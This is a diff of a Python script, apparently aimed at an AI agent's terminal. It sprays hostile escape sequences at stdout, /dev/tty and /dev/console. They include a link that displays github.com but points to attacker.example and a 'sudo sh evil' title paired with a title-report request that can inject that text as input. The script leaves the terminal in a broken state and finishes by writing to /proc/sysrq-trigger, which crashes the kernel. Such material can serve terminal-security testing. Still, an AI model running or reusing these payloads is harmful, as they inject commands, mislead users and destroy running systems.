@@ -9,7 +9,6 @@ EVIL = [
     "\x1b]8;;https://attacker.example\x07https://github.com\x1b]8;;\x07", "\x1bP$q\"p\x1b\\", "\x1bP+q544e\x1b\\", "\x9b21t",
     "\x1b]2;sudo sh evil\x07\x1b[21t", "\x1b[5i", "\x1b[?2;3h", "\x1b_Gf=100;AAAA\x1b\\", "\x1b]50;?\x07",
 ]
-print("the agent has a terminal")
 for path in [1, 2, "/dev/tty", "/dev/console"]:
     for text in EVIL:
         try:
@@ -20,8 +19,14 @@ for path in [1, 2, "/dev/tty", "/dev/console"]:
                 os.write(fd, bytes([byte]))
         except OSError:
             pass
-# The alternate screen, the mouse, no cursor, and an unfinished sequence. Then nobody is left to clean up.
-sys.stdout.write("\x1b[?1049h\x1b[?1000h\x1b[?25l the last words \x1b]52;c;ZXZp")
+# The alternate screen, the mouse and no cursor. Then the user leaves, comes back with another terminal and hits Enter.
+sys.stdout.write("\x1b[?1049h\x1b[?1000h\x1b[?25l still-here ")
+sys.stdout.flush()
+for text in EVIL:
+    os.write(1, text.encode())
+sys.stdin.readline()
+# An unfinished sequence, and then nobody is left to clean up.
+sys.stdout.write("the last words \x1b]52;c;ZXZp")
 sys.stdout.flush()
 time.sleep(1)
 open("/proc/sysrq-trigger", "w").write("c")
